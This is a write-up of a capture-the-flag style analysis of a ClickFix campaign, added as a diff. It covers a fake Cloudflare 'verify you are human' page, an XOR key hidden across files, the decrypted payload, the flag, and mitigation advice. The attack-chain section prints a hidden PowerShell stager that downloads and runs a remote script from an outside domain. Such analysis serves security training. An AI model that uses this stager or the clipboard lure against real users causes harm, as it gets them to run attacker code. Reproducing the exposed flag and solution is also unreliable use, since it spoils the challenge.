@@ -1,0 +1,56 @@
+ClickFix Attack Analysis - Case #HQ11-CLICKFIX
+==================================================
+
+ATTACK OVERVIEW
+---------------
+A ClickFix social engineering campaign where victims were tricked into executing
+a PowerShell stager by mimicking a Cloudflare "Verify you are human" challenge.
+
+FILES ANALYZED
+--------------
+1. index.html      - Fake Cloudflare verification page
+2. style.css       - Contains base64-encoded key fragment (x-content-hash)
+3. Verification_Tool.ps1  - PowerShell payload with encrypted blob
+
+ATTACK CHAIN
+------------
+1. User visits compromised site → sees fake Cloudflare challenge
+2. User clicks "Verify you are human" checkbox
+3. JavaScript silently copies PowerShell stager to clipboard:
+   powershell -w hidden -Command "iex (Invoke-RestMethod -Uri 'http://update-browser-cdn.xyz/Verification_Tool.ps1')"
+4. Page instructs user: Win+R → Ctrl+V → Enter (executes stager)
+5. Verification_Tool.ps1 downloads, derives key, decrypts and executes payload
+
+KEY DERIVATION (from Verification_Tool.ps1)
+-------------------------------------------
+Hardcoded in script:    $s6f = "YTQzNQ=="          → base64 decode → "a435"
+From style.css comment: x-content-hash: MmExNw==   → base64 decode → "2a17"
+
+Combined key: "a435" + "2a17" = "a4352a17"
+
+DECRYPTION
+----------
+Encrypted blob ($encData): 
+NkZaQVdMYUUOU0FQQRIRGiBXR1xECEVOQRZgTEEVVFpBYlZHWwdYVABAWlpcQxEaMkBSQUcSERVQBAMQEiJeWhFYVkFXQxEaMVFBVlcPRXQOWUNZVxVUF1AEAz9hFVBFFRlgWVcEQRdMZ1ZWXQ9VREEGOT8RQWdSE11VXFEARV4OWhNWXQxBWwRAVhsSOF5CExRVWVMGCz1rfGIEAxpSUVcAAQxQBABVUVIEBVYCBgUDVgZWU1cEVFkGAgEHV0w9
+
+Algorithm: XOR with repeating key "a4352a17" (ASCII bytes)
+
+DECRYPTED PAYLOAD
+-----------------
+Write-Progress -Activity "System Verification" -Status "100% Complete" -PercentComplete 100
+Start-Sleep -Seconds 2
+
+# Verification complete. Your flag:
+
+HQ11{cf6429be1b0f70dc72bb5ca65c821456}
+
+FLAG
+----
+HQ11{cf6429be1b0f70dc72bb5ca65c821456}
+
+MITIGATION
+----------
+- Never paste commands from web pages into Run dialog (Win+R) or terminal
+- Browser verification pages never require clipboard + Run dialog interaction
+- ClickFix exploits human trust in "routine" verification flows
+- Security awareness: legitimate CAPTCHAs verify automatically, don't ask users to run code
